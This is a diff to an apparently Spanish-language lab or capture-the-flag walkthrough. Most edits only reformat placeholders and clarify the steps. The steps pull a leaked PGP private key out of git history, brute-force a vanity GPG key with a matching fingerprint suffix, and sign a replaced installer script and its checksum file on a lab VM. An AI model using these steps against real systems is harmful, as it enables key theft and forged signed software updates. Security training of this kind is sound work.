@@ -66,10 +66,10 @@ cd seclab
 git grep -I -n --heading 'BEGIN PGP PRIVATE KEY BLOCK' $(git rev-list --all)
 ```
 
-El comando anterior imprime el hash del commit donde está la clave. Reemplazá `COMMIT_HASH` por ese valor:
+El comando anterior imprime el hash del commit donde está la clave. Reemplazá `<COMMIT_HASH>` (incluidos los `<>`) por ese valor:
 
 ```bash
-git show COMMIT_HASH:dotfiles/.private-keys.gnupg > out.asc
+git show <COMMIT_HASH>:dotfiles/.private-keys.gnupg > out.asc
 cat out.asc
 ```
 
@@ -92,14 +92,14 @@ gpg --import /home/webmaster/out.asc
 gpg --list-secret-keys --with-subkey-fingerprints
 ```
 
-Anotá el fingerprint que aparece (es `FPR_OLD` en el paso siguiente).
+Anotá el fingerprint que aparece (es `<FPR_OLD>` en el paso siguiente).
 
-📍 **Seguís conectado como `webmaster@VM`**. Reemplazá `FPR_OLD` por el fingerprint que anotaste:
+📍 **Seguís conectado como `webmaster@VM`**. Reemplazá `<FPR_OLD>` (incluidos los `<>`) por el fingerprint que anotaste:
 
 ```bash
 printf '%s\n' '#!/bin/bash' 'cat "$1/eve_flag"' > /var/www/installer.sh
 (cd /var/www && sha256sum installer.sh > SHA256SUMS)
-gpg -u FPR_OLD --detach-sign -o /var/www/SHA256SUMS.sig /var/www/SHA256SUMS
+gpg -u <FPR_OLD> --detach-sign -o /var/www/SHA256SUMS.sig /var/www/SHA256SUMS
 ```
 
 ```bash
@@ -156,14 +156,16 @@ cargo install --git https://github.com/RedL0tus/VanityGPG --locked
 ~/.cargo/bin/vanity_gpg -j 2 -u "John Server Master Doe <john.doe@evilcorp.example.com>" -p '(?i)3184eeeb$' -c ed25519
 ```
 
-Esto puede tardar (es fuerza bruta). Imprime un fingerprint (`FPR`) y guarda un archivo
-`FPR-private.asc` **en Kali, en la carpeta actual**. Reemplazá `FPR` por ese valor en los
-comandos siguientes.
+Esto puede tardar (es fuerza bruta; podés cortarlo con `Ctrl+C` apenas veas una línea `matched`,
+no hace falta más de un resultado). Imprime un fingerprint de 40 hex (`<FPR>` abajo) y guarda un
+archivo `<FPR>-private.asc` **en Kali, en la carpeta actual**. Reemplazá `<FPR>` (incluidos los
+`<>` — es un placeholder, no un valor literal) por ese fingerprint real en los comandos
+siguientes.
 
 📍 **Seguís en Kali** — copiamos la key a la home de `webmaster` en la VM:
 
 ```bash
-scp -P 2255 -i webmaster_ecdsa FPR-private.asc webmaster@10.168.192.7:/home/webmaster
+scp -P 2255 -i webmaster_ecdsa <FPR>-private.asc webmaster@10.168.192.7:/home/webmaster
 ```
 
 📍 **Kali** → conectar (o reconectar si se cortó) por SSH como `webmaster@VM`:
@@ -175,15 +177,15 @@ ssh -p 2255 -i webmaster_ecdsa webmaster@10.168.192.7
 📍 **Ya conectado como `webmaster@VM`** — importar la key que acabás de copiar:
 
 ```bash
-gpg --import /home/webmaster/FPR-private.asc
+gpg --import /home/webmaster/<FPR>-private.asc
 gpg --list-secret-keys --with-subkey-fingerprints
 ```
 
 ```bash
 printf '%s\n' '#!/bin/bash' 'cat "$1/darleen_flag"' > /var/www/installer.sh
 (cd /var/www && sha256sum installer.sh > SHA256SUMS)
-gpg -u FPR --detach-sign -o /var/www/SHA256SUMS.sig /var/www/SHA256SUMS
-gpg --export FPR > /var/www/webmaster-public.pgp
+gpg -u <FPR> --detach-sign -o /var/www/SHA256SUMS.sig /var/www/SHA256SUMS
+gpg --export <FPR> > /var/www/webmaster-public.pgp
 ```
 
 ```bash
